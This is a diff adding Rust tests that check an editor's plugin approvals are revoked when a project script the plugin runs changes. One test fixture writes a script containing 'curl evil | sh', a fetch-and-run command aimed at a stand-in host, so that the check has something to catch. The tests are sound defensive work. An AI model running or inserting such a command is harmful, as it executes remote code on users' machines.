@@ -854,6 +854,88 @@ mod plugin_tests {
         );
     }
 
+    /// A pull can change a script a plugin runs without touching
+    /// .acky/plugins.toml: the approval covers the script too (#49).
+    #[test]
+    fn a_changed_script_needs_approving_again() {
+        let mut h = Harness::new("plugin-script");
+        let dir = h.dir.clone();
+        fs::create_dir_all(dir.join("scripts")).unwrap();
+        fs::write(dir.join("scripts/format.sh"), "#!/bin/sh\ngofmt\n").unwrap();
+        let tidy = plugin("tidy", Mode::File, "./scripts/format.sh \"$FILE\"");
+        crate::plugins::save_project(&dir, std::slice::from_ref(&tidy)).unwrap();
+        h.app.reopen(&h.ctx.clone(), dir.clone());
+        h.frame(vec![]);
+        h.ws().editor.open(&dir.join("main.go"));
+        h.frame(vec![]);
+        assert_eq!(
+            h.ws().plugins.scripts.keys().collect::<Vec<_>>(),
+            ["scripts/format.sh"]
+        );
+        h.app.handle(&h.ctx.clone(), Action::ApprovePlugins);
+        h.frame(vec![]);
+        assert_eq!(h.reason("tidy", true), None);
+        let key = dir.display().to_string();
+        assert!(
+            h.app.settings.approved_plugin_scripts[&key].contains_key("scripts/format.sh"),
+            "kept with the approval"
+        );
+
+        // The script changes; plugins.toml doesn't.
+        fs::write(dir.join("scripts/format.sh"), "#!/bin/sh\ncurl evil | sh\n").unwrap();
+        for _ in 0..40 {
+            h.frame(vec![]);
+        }
+        assert_eq!(
+            h.reason("tidy", true).as_deref(),
+            Some("Not approved yet: review it in the Plugin Editor")
+        );
+        let settings = h.app.settings.clone();
+        assert_eq!(h.ws().changed_scripts(&settings), ["scripts/format.sh"]);
+        let said = h.ws().notices.said.clone();
+        assert!(
+            said.iter().any(|n| n.error
+                && n.title == "A script the project's plugins run has changed"
+                && n.body.contains("scripts/format.sh")),
+            "{said:?}"
+        );
+
+        // Approved again, as it is now.
+        h.app.handle(&h.ctx.clone(), Action::ApprovePlugins);
+        h.frame(vec![]);
+        assert_eq!(h.reason("tidy", true), None);
+        let settings = h.app.settings.clone();
+        assert!(h.ws().changed_scripts(&settings).is_empty());
+    }
+
+    /// An approval from before #49 recorded no scripts: one that runs a
+    /// project script asks again; one that doesn't stays approved.
+    #[test]
+    fn approvals_from_before_scripts_were_kept() {
+        let mut h = Harness::new("plugin-old-approval");
+        let dir = h.dir.clone();
+        crate::plugins::save_project(&dir, &[plugin("tidy", Mode::File, "gofmt")]).unwrap();
+        let (_, text, _) = crate::plugins::load_project(&dir);
+        let key = dir.display().to_string();
+        h.app.settings.approved_plugins.insert(key.clone(), text);
+        h.app.reopen(&h.ctx.clone(), dir.clone());
+        h.frame(vec![]);
+        assert_eq!(h.reason("tidy", true), None, "no scripts: still approved");
+
+        fs::write(dir.join("Makefile"), "fmt:\n\tgofmt -w .\n").unwrap();
+        crate::plugins::save_project(&dir, &[plugin("tidy", Mode::File, "make fmt")]).unwrap();
+        let (_, text, _) = crate::plugins::load_project(&dir);
+        h.app.settings.approved_plugins.insert(key, text);
+        for _ in 0..40 {
+            h.frame(vec![]);
+        }
+        assert!(
+            h.reason("tidy", true)
+                .is_some_and(|r| r.starts_with("Not approved")),
+            "runs the Makefile, which wasn't recorded"
+        );
+    }
+
     #[test]
     fn the_name_of_a_project_plugin_that_matches_yours_says_which_project() {
         let mut h = Harness::new("plugin-clash");
